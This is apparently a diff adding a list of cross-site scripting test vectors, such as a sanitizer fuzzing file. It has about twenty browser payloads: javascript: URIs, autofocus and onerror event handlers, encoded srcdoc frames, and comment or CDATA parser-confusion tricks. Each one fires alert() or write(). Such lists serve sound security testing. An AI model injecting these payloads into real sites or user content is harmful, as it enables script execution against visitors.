@@ -1,1 +1,39 @@
+<form id="test"></form><button form="test" formaction="javascript:alert(1)">X</button>
+
 notextile.. <script type="text/javascript">alert(2)</script>
+
+<input onfocus=write(1) autofocus>
+
+<input onblur=write(1) autofocus><input autofocus>
+
+<video poster=javascript:alert(9)//></video>
+
+<body onscroll=alert(1)><br><br><br><br><br><br>...<br><br><br><br><input autofocus>
+
+<video><source onerror="alert(1)">
+
+<video onerror="alert(1)"><source></source></video>
+
+<form><button formaction="javascript:alert(1)">X</button>
+
+<body oninput=alert(1)><input autofocus>
+
+<math href="javascript:alert(1)">CLICKME</math>  <math> <!-- up to FF 13 --> <maction actiontype="statusline#http://google.com" xlink:href="javascript:alert(2)">CLICKME</maction>  <!-- FF 14+ --> <maction actiontype="statusline" xlink:href="javascript:alert(3)">CLICKME<mtext>http://http://google.com</mtext></maction> </math>
+
+<iframe srcdoc="&lt;img src&equals;x:x onerror&equals;alert&lpar;1&rpar;&gt;" />
+
+<picture><source srcset="x"><img onerror="alert(1)"></picture>  <picture><img srcset="x" onerror="alert(1)"></picture>  <img srcset=",,,,,x" onerror="alert(1)">
+
+<iframe srcdoc="<svg onload=alert(1)&nvgt;"></iframe>  <a href="javascript:&apos;<svg onload&equals;alert&lpar;1&rpar;&nvgt;&apos;">CLICK</a>
+
+<table background="javascript:alert(1)"></table>
+
+<!--<img src="--><img src=x onerror=alert(1)//">
+
+<comment><img src="</comment><img src=x onerror=alert(1)//">
+
+<!-- up to Opera 11.52, FF 3.6.28 --> <![><img src="]><img src=x onerror=alert(1)//">  <!-- IE9+, FF4+, Opera 11.60+, Safari 4.0.4+, GC7+ --> <svg><![CDATA[><image xlink:href="]]><img src=xx:x onerror=alert(2)//"></svg>
+
+<head><base href="javascript://"/></head><body><a href="/. /,alert(11)//#">XXX</a></body>
+
+<form id=test onforminput=alert(1)><input></form><button form=test onformchange=alert(2)>X</button>
